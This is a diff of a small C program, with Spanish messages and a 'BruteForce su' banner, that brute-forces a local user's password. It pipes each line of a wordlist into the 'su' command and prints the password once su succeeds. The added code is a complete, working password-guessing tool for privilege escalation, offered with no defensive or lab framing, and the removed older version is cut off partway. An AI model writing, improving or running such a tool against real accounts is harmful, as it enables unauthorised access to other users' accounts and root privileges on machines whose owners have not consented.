@@ -2,79 +2,97 @@
 #include <stdlib.h>
 #include <string.h>
 #include <unistd.h>
-#include <signal.h>
+#include <sys/types.h>
 #include <sys/wait.h>
+#include <fcntl.h>
 
-void mostrarAyuda() {
-    printf("Uso: %s USUARIO DICCIONARIO [-t|--threads NUMERO]\n", program_invocation_name);
-    printf("Se deben especificar tanto el nombre de usuario como el archivo de diccionario.\n");
-    exit(1);
+const char *escGreen = "\033[1;32m",
+	*escBlue = "\033[1;34m",
+	*escReset = "\033[0m";
+
+void mostrarAyuda(const char *progname) {
+	printf("Uso: %s USUARIO DICCIONARIO\n"
+		"Se deben especificar tanto el nombre de usuario como "
+		"el archivo de diccionario.\n", progname);
+	exit(1);
 }
 
 void imprimirBanner() {
-    printf("\033[1;34m\n");
-    printf("******************************\n");
-    printf("*     BruteForce SU         *\n");
-    printf("******************************\n");
-    printf("\033[0m\n");
+	printf("%s\n"
+		"******************************\n"
+		"*       BruteForce su        *\n"
+		"******************************\n%s\n", escBlue, escReset);
 }
 
-void finalizar(int signal) {
-    printf("\033[1;31m\nFinalizando el script\033[0m\n");
-    exit(0);
+int probarPass(const char *password, const char *usuario) {
+	int pipefd[2];
+	pid_t pid;
+
+	if (pipe(pipefd) == -1 || (pid = fork()) == -1) {
+		perror("Error en pipe o fork");
+		return 0;
+	}
+
+	if (pid == 0) {
+		close(pipefd[1]);
+
+		int inerr = (dup2(pipefd[0], STDIN_FILENO) == -1),
+			outerr = (dup2(open("/dev/null", O_WRONLY), STDERR_FILENO) == -1);
+
+		if (inerr || outerr) {
+			perror("Error en redirección de entrada o salida");
+			exit(1);
+		}
+
+		execlp("su", "su", usuario, (char *)NULL);
+		perror("execlp");
+		exit(1);
+	}
+
+	close(pipefd[0]);
+	write(pipefd[1], password, strlen(password));
+	write(pipefd[1], "\n", 1);
+	close(pipefd[1]);
+
+	int status;
+	waitpid(pid, &status, 0);
+	return WIFEXITED(status) && WEXITSTATUS(status) == 0;
 }
 
-void probarContraseña(char *password, char *usuario) {
-    pid_t child_pid = fork();
+void ataqueConForks(const char *diccionario, const char *usuario) {
+	FILE *file = fopen(diccionario, "r");
 
-    if (child_pid == 0) { // Proceso hijo
-        char *command[] = {"su", usuario, "-c", "echo Hello", NULL};
-        char *password_input = strdup(password);
+	if (!file) {
+		perror("Error abriendo el archivo");
+		exit(1);
+	}
 
-        if (password_input == NULL) {
-            perror("Error duplicando la cadena de contraseña");
-            exit(1);
-        }
+	char line[256];
 
-        FILE *pipe = popen("su", "w");
+	while (fgets(line, sizeof(line), file)) {
+		line[strcspn(line, "\n")] = 0;
 
-        if (pipe == NULL) {
-            perror("Error abriendo el pipe");
-            exit(1);
-        }
+		printf("Probando contraseña: %s\n", line);
 
-        fprintf(pipe, "%s\n", password_input);
-        fclose(pipe);
-        free(password_input);
+		if (probarPass(line, usuario)) {
+			printf("%sContraseña encontrada para el usuario %s: %s%s\n",
+				escGreen, usuario, line, escReset);
+			break;
+		}
+	}
 
-        exit(0);
-    } else if (child_pid > 0) { // Proceso padre
-        int status;
-        waitpid(child_pid, &status, 0);
-
-        if (WIFEXITED(status) && WEXITSTATUS(status) == 0) {
-            printf("\033[1;32mContraseña encontrada para el usuario %s: %s\033[0m\n", usuario, password);
-            killpg(getpid(), SIGKILL); // Matar todos los procesos en el grupo de procesos
-        }
-    } else {
-        perror("Error creando el proceso hijo");
-        exit(1);
-    }
+	fclose(file);
 }
 
-void ataqueConForks(char *diccionario, char *usuario, int numThreads) {
-    FILE *file = fopen(diccionario, "r");
+int main(int argc, char *argv[]) {
+	if (argc < 3) {
+		mostrarAyuda(argv[0]);
+	}
 
-    if (file == NULL) {
-        perror("Error abriendo el archivo");
-        exit(1);
-    }
+	imprimirBanner();
 
-    char *line = NULL;
-    size_t len = 0;
-    ssize_t read;
+	const char *usuario = argv[1], *diccionario = argv[2];
 
-    while ((read = getline(&line, &len, file)) != -1) {
-        line[strcspn(line, "\n")] = 0; // Eliminar el salto de línea al final
-
-       
+	ataqueConForks(diccionario, usuario);
+	return 0;
+}
